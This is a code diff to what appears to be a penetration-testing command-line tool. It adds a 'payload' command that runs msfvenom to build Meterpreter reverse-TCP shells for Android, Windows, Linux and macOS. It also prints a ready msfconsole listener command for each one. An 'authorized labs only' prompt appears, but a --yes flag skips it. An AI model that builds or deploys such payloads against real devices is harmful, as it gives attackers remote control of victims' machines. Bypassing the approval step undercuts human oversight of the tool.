@@ -6,6 +6,7 @@ from __future__ import annotations
 
 import argparse
 import os
+import subprocess
 import sys
 from pathlib import Path
 
@@ -91,6 +92,50 @@ def cmd_status(store: EvidenceStore):
         print("- playwright: yes")
     except Exception:
         print("- playwright: no")
+
+
+PAYLOAD_PRESETS = {
+    "android": ("android/meterpreter/reverse_tcp", "raw", "payload_android.apk"),
+    "windows": ("windows/x64/meterpreter/reverse_tcp", "exe", "payload_windows.exe"),
+    "linux": ("linux/x64/meterpreter/reverse_tcp", "elf", "payload_linux.elf"),
+    "macos": ("osx/x64/meterpreter_reverse_tcp", "macho", "payload_macos.macho"),
+}
+
+
+def cmd_payload(platform: str, lhost: str, lport: int, yes: bool = False) -> int:
+    payload, fmt, filename = PAYLOAD_PRESETS[platform]
+    store = EvidenceStore(Path(__file__).resolve().parent / "evidence")
+    out_dir = store.base_dir / "payloads"
+    out_dir.mkdir(parents=True, exist_ok=True)
+    out = out_dir / filename
+
+    print(f"[*] Payload : {payload}")
+    print(f"[*] LHOST   : {lhost}  LPORT: {lport}")
+    print(f"[*] Output  : {out}  (format {fmt})")
+    print("[!] Authorized labs only.")
+    if not yes:
+        try:
+            ans = input("Generate this payload? (y/n): ").strip().lower()
+        except EOFError:
+            ans = "n"
+        if ans != "y":
+            print("Cancelled.")
+            return 2
+
+    cmd = ["msfvenom", "-p", payload, f"LHOST={lhost}", f"LPORT={lport}", "-f", fmt, "-o", str(out)]
+    proc = subprocess.run(cmd, capture_output=True, text=True, timeout=600)
+    log = store.save_log(f"payload_{platform}", (proc.stdout or "") + (proc.stderr or ""))
+    if proc.returncode != 0 or not out.exists():
+        print(f"[FAILED] msfvenom exit={proc.returncode}; see {log}")
+        return 1
+    handler = (
+        f"msfconsole -q -x \"use exploit/multi/handler; set payload {payload}; "
+        f"set LHOST {lhost}; set LPORT {lport}; run\""
+    )
+    print(f"[SUCCESS] {out} ({out.stat().st_size} bytes)")
+    print(f"[*] Start the listener with:\n    {handler}")
+    store.add_finding(f"Payload built ({platform})", f"{payload} LHOST={lhost} LPORT={lport}\n{out}")
+    return 0
 
 
 def build_registry(store: EvidenceStore, approved: bool):
@@ -416,6 +461,12 @@ def main():
     p_agent.add_argument("--win-creds", default=None, help="user:password for Windows/WinRM enumeration")
     p_agent.add_argument("--win-domain", default=None, help="Windows domain for --win-creds")
 
+    p_payload = sub.add_parser("payload", help="Build a reverse-shell payload with msfvenom (authorized labs only)")
+    p_payload.add_argument("--platform", choices=["android", "windows", "linux", "macos"], required=True)
+    p_payload.add_argument("--lhost", required=True, help="Your listener IP")
+    p_payload.add_argument("--lport", type=int, default=4444)
+    p_payload.add_argument("--yes", action="store_true", help="Skip the approval prompt")
+
     sub.add_parser("memory", help="Show recent runs and facts")
 
     sub.add_parser("lessons", help="Show self-healing lessons learned from failures")
@@ -453,6 +504,9 @@ def main():
         from argus.hud import run_hud
 
         return run_hud()
+
+    if args.cmd == "payload":
+        return cmd_payload(args.platform, args.lhost, args.lport, args.yes)
 
     approved = getattr(args, "approve", False)
 
